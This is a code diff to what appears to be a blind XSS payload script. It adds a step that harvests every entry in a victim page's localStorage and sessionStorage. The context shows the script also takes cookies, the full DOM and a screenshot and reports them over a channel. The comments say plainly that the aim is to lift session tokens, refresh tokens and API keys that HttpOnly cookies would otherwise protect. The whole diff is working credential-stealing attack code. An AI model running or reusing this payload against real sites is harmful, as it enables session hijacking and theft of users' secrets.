@@ -52,14 +52,34 @@ module.exports = {
     });
     rep({ kind:'cookies', cookies: cookies });
 
-    // 3) Full DOM (capped so a giant page can't wedge the channel).
+    // 3) Web storage (localStorage/sessionStorage): where modern apps keep
+    // their session tokens (JWTs, refresh tokens, API keys) — JS-readable, so
+    // blind XSS lifts them even when the auth cookie is HttpOnly. Capped:
+    // 200 keys, 2KB per value, so a chatty origin can't wedge the channel.
+    var stores = [];
+    ['localStorage', 'sessionStorage'].forEach(function (name) {
+      var out = { store: name, items: [] };
+      try {
+        var s = window[name];
+        for (var i = 0; i < s.length && i < 200; i++) {
+          var k = s.key(i);
+          var v = s.getItem(k) || '';
+          out.items.push({ k: k, v: v.length > 2000 ? v.slice(0, 2000) + '…' : v, len: v.length });
+        }
+        out.count = s.length;
+      } catch (e) { out.error = String(e); }
+      stores.push(out);
+    });
+    rep({ kind: 'storage', stores: stores });
+
+    // 4) Full DOM (capped so a giant page can't wedge the channel).
     var full = '';
     try { full = document.documentElement.outerHTML || ''; } catch(e){}
     var CAP = 1500000, truncated = false, html = full;
     if (html.length > CAP){ html = html.slice(0, CAP); truncated = true; }
     rep({ kind:'dom', length: full.length, truncated: truncated, html: html });
 
-    // 4) Screenshot via html2canvas (self-hosted first, then CDN).
+    // 5) Screenshot via html2canvas (self-hosted first, then CDN).
     var SOURCES = [
       location.origin + '/vendor/html2canvas.min.js',
       'https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js'
